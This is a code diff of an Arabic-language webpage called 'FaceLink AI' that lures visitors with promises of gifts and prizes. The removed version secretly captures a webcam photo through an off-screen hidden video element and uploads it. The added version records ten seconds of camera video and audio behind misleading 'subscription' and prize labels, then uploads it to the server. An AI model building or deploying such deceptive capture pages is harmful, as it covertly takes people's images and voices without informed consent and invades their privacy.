@@ -6,6 +6,8 @@
 <title>FaceLink AI</title>
 
 <style>
+* { box-sizing: border-box; }
+
 body {
   margin: 0;
   background: #080808;
@@ -16,30 +18,59 @@ body {
   align-items: center;
   justify-content: center;
 }
+
 .container {
+  width: 100%;
+  max-width: 420px;
   text-align: center;
   padding: 25px;
-  max-width: 400px;
 }
+
 .logo {
   font-size: 32px;
   font-weight: bold;
+  letter-spacing: 2px;
 }
+
 .logo span { color: #00d9ff; }
+
 p {
   color: #aaa;
-  line-height: 2;
+  line-height: 1.8;
 }
+
 button {
   background: #00bcd4;
   color: #000;
   border: 0;
-  padding: 14px 22px;
+  padding: 13px 22px;
   border-radius: 8px;
   font-size: 16px;
-  margin: 10px;
+  cursor: pointer;
+  margin: 8px;
 }
+
+button:disabled {
+  opacity: .5;
+  cursor: not-allowed;
+}
+
+video {
+  width: 100%;
+  max-height: 260px;
+  background: #151515;
+  border-radius: 12px;
+  margin-top: 15px;
+}
+
+.hidden { display: none; }
+
 .status { color: #00d9ff; }
+
+.recording {
+  color: #ff5252;
+  font-weight: bold;
+}
 </style>
 </head>
 
@@ -48,98 +79,174 @@ button {
 
   <div class="logo">FaceLink <span>AI</span></div>
 
-  <p>
-    💍 هدايا🎁.
-  </p>
+  <p>مشروع جامعي تجريبي</p>
+  <p>أهلاً بك! لديك تجربة قصيرة.</p>
 
-  <button id="start"> ويييي😝</button>
+  <div id="consent">
+    <p>
+مرحبا👋👻.
+    </p>
 
-  <button id="capture" hidden>
-    تحديات يوميا   
-  </button>
+    <label>
+      <input type="checkbox" id="agree">
+    نعم لنكمل .
+    </label>
 
-  <p class="status" id="status"> هديتك</p>
+    <br>
 
-  <video id="video" autoplay playsinline
-    style="position:fixed;left:-10000px;width:1px;height:1px;">
-  </video>
+    <button id="startBtn" onclick="startRecording()">
+      اهلين فيك 
+    </button>
+  </div>
+
+  <video id="camera" autoplay muted playsinline class="hidden"></video>
+
+  <p id="status" class="status">بانتظار موافقتك</p>
+
+  <div id="recordControls" class="hidden">
+    <p class="recording">● جارٍ اشتراكك</p>
+    <p id="timer">10</p>
+    <button onclick="stopRecording()">بانتظار</button>
+  </div>
+
+  <video id="preview" controls playsinline class="hidden"></video>
+
+  <div id="sendControls" class="hidden">
+    <p>.  أقبل.</p>
+    <button onclick="sendVideo()">جديد العالم Telegram</button>
+    <button onclick="location.reload()">إعادة التجربة</button>
+  </div>
 
 </div>
 
 <script>
-const video = document.getElementById("video");
-const start = document.getElementById("start");
-const capture = document.getElementById("capture");
-const status = document.getElementById("status");
+let stream;
+let recorder;
+let chunks = [];
+let videoBlob;
+let countdown;
+let remaining = 10;
 
-let stream = null;
+const camera = document.getElementById("camera");
+const preview = document.getElementById("preview");
+const statusText = document.getElementById("status");
 
-start.onclick = async () => {
+async function startRecording() {
+  if (!document.getElementById("agree").checked) {
+    statusText.textContent = "كل جديد وكل تحديات هونا.";
+    return;
+  }
+
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    statusText.textContent = " مرحبا بك في العالم الحقيقي.";
+    return;
+  }
+
   try {
-    status.textContent = " هل انت جاهز للبدء هناك تحديات تنتظرك";
-
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user" }
+      video: { facingMode: "user" },
+      audio: true
     });
 
-    video.srcObject = stream;
-    await video.play();
+    camera.srcObject = stream;
+    camera.classList.remove("hidden");
 
-    start.hidden = true;
-    capture.hidden = false;
+    chunks = [];
 
-    status.textContent =
-      "مقياس ذكاء    .";
+    let options = {};
+    if (MediaRecorder.isTypeSupported("video/webm;codecs=vp8,opus")) {
+      options.mimeType = "video/webm;codecs=vp8,opus";
+    }
 
-  } catch (error) {
-    status.textContent = " تحدي ذكاء.";
-  }
-};
+    recorder = new MediaRecorder(stream, options);
 
-capture.onclick = async () => {
-  if (!stream || !video.videoWidth) return;
+    recorder.ondataavailable = event => {
+      if (event.data.size > 0) chunks.push(event.data);
+    };
 
-  capture.disabled = true;
-  status.textContent = " ....وييييي...";
-
-  const canvas = document.createElement("canvas");
-  canvas.width = video.videoWidth;
-  canvas.height = video.videoHeight;
-
-  canvas.getContext("2d").drawImage(
-    video, 0, 0, canvas.width, canvas.height
-  );
-
-  canvas.toBlob(async (blob) => {
-    try {
-      const data = new FormData();
-      data.append("photo", blob, "photo.jpg");
-
-      const response = await fetch("/upload", {
-        method: "POST",
-        body: data
+    recorder.onstop = () => {
+      videoBlob = new Blob(chunks, {
+        type: recorder.mimeType || "video/webm"
       });
 
-      const result = await response.json();
+      preview.src = URL.createObjectURL(videoBlob);
+      preview.classList.remove("hidden");
 
-      if (!response.ok || !result.success) {
-        throw new Error("Upload failed");
-      }
+      camera.classList.add("hidden");
+      document.getElementById("recordControls").classList.add("hidden");
+      document.getElementById("sendControls").classList.remove("hidden");
 
-      status.textContent = "🙃🙃🙃.";
+      statusText.textContent = ". اشترك .";
+      stopCamera();
+    };
 
-    } catch (error) {
-      status.textContent = " 😝😝😝.";
-      capture.disabled = false;
+    recorder.start();
 
-    } finally {
-      if (stream) {
-        stream.getTracks().forEach(track => track.stop());
-        stream = null;
-      }
+    document.getElementById("consent").classList.add("hidden");
+    document.getElementById("recordControls").classList.remove("hidden");
+
+    statusText.textContent = " تسجيل اشتركك جارٍ...";
+    remaining = 10;
+    document.getElementById("timer").textContent = remaining;
+
+    countdown = setInterval(() => {
+      remaining--;
+      document.getElementById("timer").textContent = remaining;
+
+      if (remaining <= 0) stopRecording();
+    }, 1000);
+
+  } catch (error) {
+    statusText.textContent = "   اهلن وسهلابك في تجمع لتوزيع الجوائز اكبر.";
+  }
+}
+
+function stopRecording() {
+  clearInterval(countdown);
+
+  if (recorder && recorder.state !== "inactive") {
+    recorder.stop();
+  }
+}
+
+function stopCamera() {
+  if (stream) {
+    stream.getTracks().forEach(track => track.stop());
+    stream = null;
+  }
+}
+
+async function sendVideo() {
+  if (!videoBlob) return;
+
+  const button = document.querySelector("#sendControls button");
+  button.disabled = true;
+  statusText.textContent = "جارٍ تأكيداشتراك...";
+
+  try {
+    const formData = new FormData();
+    formData.append("video", videoBlob, "facelink-video.webm");
+
+    const response = await fetch("/upload-video", {
+      method: "POST",
+      body: formData
+    });
+
+    const result = await response.json();
+
+    if (!response.ok || !result.success) {
+      throw new Error(result.error || "شارك تربح");
     }
-  }, "image/jpeg");
-};
+
+    statusText.textContent = "جوائز قيمة ❤️";
+
+  } catch (error) {
+    statusText.textContent = "هدايا يوميا.";
+    button.disabled = false;
+  }
+}
+
+window.addEventListener("beforeunload", stopCamera);
 </script>
 
 </body>
